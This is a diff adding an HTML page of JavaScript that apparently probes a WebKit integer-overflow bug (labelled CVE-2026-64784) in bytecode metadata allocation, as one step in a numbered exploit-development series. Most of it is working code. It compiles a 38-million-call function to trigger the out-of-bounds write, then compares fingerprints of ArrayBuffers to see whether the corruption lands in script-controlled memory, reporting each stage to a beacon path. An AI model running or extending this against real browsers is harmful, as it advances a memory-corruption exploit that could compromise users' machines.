@@ -1,0 +1,106 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p854 — the entry-894 OOB of CVE-2026-64784: measurement layer 2.
+//
+// The CVE mechanism (WebKit 97df94ead0): UnlinkedMetadataTable::finalize()
+// computes `offset += numberOfEntries * metadataSize(opcode)` in u32.
+// At 38M op-calls, 4.3 GB of metadata leaves a 100KB buffer — the OOB
+// starts at entry 894 per the p615 law. The OOB writes are the
+// METADATA table slots themselves.
+//
+// Detection layer 2 (the p853 correction removed layer-1): instead of
+// timing, measure ALLOCATION INTERLEAVING — the metadata table is
+// allocated via JSC's Heap allocator. A run of 38M compiles will
+// allocate/f MASSIVELY; we can detect the OOB by *interleaving a
+// large-yet-known allocation pattern* AFTER each 38M compile, and
+// watching for the ALLOCATION SIZE distribution change.
+//
+// Concretely:
+//   stage A: baseline allocation census — allocate 256 x 1MB ArrayBuffer(s)
+//            and read their byteAt(0)/byteAt(n) — the pattern is our
+//            "before" window.
+//   stage B: 1x 38M compile.
+//   stage C: repeat the SAME 256-array alloc — if ANY array's
+//            byte-pattern changed that we didn't write, the OOB
+//            landed inside our userland-allocated memory.
+//
+// CRASH_CLASS: MODERATE (multi-GB compile but survived in p851)
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p854-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function fingerprint(arr, sampleIdx){
+  var b = new Uint8Array(arr);
+  var h = 0;
+  var n = Math.min(64, b.length);
+  for (var i = 0; i < n; i++){
+    var v = b[i];
+    h = (h * 31 + v) | 0;
+  }
+  return h;
+}
+
+function makeCensus(N, seed){
+  var arrs = [], hashes = [];
+  for (var i = 0; i < N; i++){
+    var a = new ArrayBuffer(1024 * 1024);
+    var u8 = new Uint8Array(a);
+    for (var j = 0; j < u8.length; j += 4096) u8[j] = (seed + i) & 0xFF;
+    arrs.push(a);
+    hashes.push(fingerprint(a, i));
+  }
+  return {arrs: arrs, hashes: hashes};
+}
+
+function main(){
+  bk('BOOT','census OOB detector');
+
+  var N = 48;   // 48 x 1MB = 48MB of userland
+  var seed = 0x42;
+
+  // Stage A: census 1
+  var c1 = makeCensus(N, seed);
+  bk('A', 'census1 hashes: ' + c1.hashes.slice(0, 8).join(','));
+
+  // Stage B: 1x 38M compile (the CVE window)
+  var t0 = Date.now();
+  var bigFn = new Function('a', 'a();'.repeat(38e6));
+  bk('B', '38M compiled ms=' + (Date.now()-t0));
+
+  // Stage C: census 2 — same shape, same seed
+  var c2 = makeCensus(N, seed);
+  var diffs = [];
+  for (var i = 0; i < N; i++){
+    if (c1.hashes[i] !== c2.hashes[i]) diffs.push(i);
+  }
+  bk('C', 'census2 vs census1 diffs: ' + diffs.length + ' ' +
+     diffs.slice(0, 8).join(','));
+
+  // Stage D: a SECOND 38M — repeat the census once more
+  var bigFn2 = new Function('a', 'a();'.repeat(38e6));
+  bk('D', 'second 38M compiled');
+  var c3 = makeCensus(N, seed);
+  var diffs2 = [];
+  for (var i2 = 0; i2 < N; i2++){
+    if (c1.hashes[i2] !== c3.hashes[i2]) diffs2.push(i2);
+  }
+  bk('E', 'census3 vs census1 diffs: ' + diffs2.length + ' ' +
+     diffs2.slice(0, 8).join(','));
+
+  // Stage F: census without ANY 38M — the "baseline churn" check
+  var c4 = makeCensus(N, seed);
+  var diffs3 = [];
+  for (var i3 = 0; i3 < N; i3++){
+    if (c1.hashes[i3] !== c4.hashes[i3]) diffs3.push(i3);
+  }
+  bk('F', 'census4 (no 38m) diffs: ' + diffs3.length + ' ' +
+     diffs3.slice(0, 8).join(','));
+
+  bk('DONE','entry-894 OOB detector complete');
+}
+main();
+</script>
+</body>
+</html>
